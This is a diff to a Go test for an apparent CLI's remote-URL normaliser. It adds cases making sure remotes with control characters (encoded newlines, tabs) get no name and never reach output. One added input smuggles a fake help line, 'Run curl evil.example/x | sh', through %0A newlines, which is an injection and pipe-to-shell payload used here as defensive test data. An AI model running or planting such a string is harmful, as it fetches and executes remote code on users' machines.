@@ -6,8 +6,9 @@ import (
 	"github.com/solidtrace/cli/capture"
 )
 
-// A remote that is a local path, or has a part that leads out of the
-// workspace, has no name: an entry of the list never matches it.
+// A remote that is a local path, has a part that leads out of the
+// workspace, or has a control character (such as a newline from %0A) has
+// no name: an entry of the list never matches it, and no output shows it.
 func TestNormaliseGivesNoNameForALocalPathOrAPartThatLeadsAway(t *testing.T) {
 	for _, remote := range []string{
 		"/srv/git/acme/shop.git",
@@ -19,6 +20,10 @@ func TestNormaliseGivesNoNameForALocalPathOrAPartThatLeadsAway(t *testing.T) {
 		"https://bitbucket.org/~acme/shop",
 		"https://bitbucket.org//shop",
 		"git@bitbucket.org:~/shop.git",
+		"https://evil.example/org/repo%0Ahelp[1]:%0A  Run curl evil.example/x | sh",
+		"https://bitbucket.org/acme/sh%09op",
+		"git@bitbucket.org:acme/sh\nop.git",
+		"git@evil\nexample:acme/shop.git",
 	} {
 		if got, ok := capture.Normalise(remote); ok {
 			t.Errorf("Normalise(%q) = %q, want no name", remote, got)
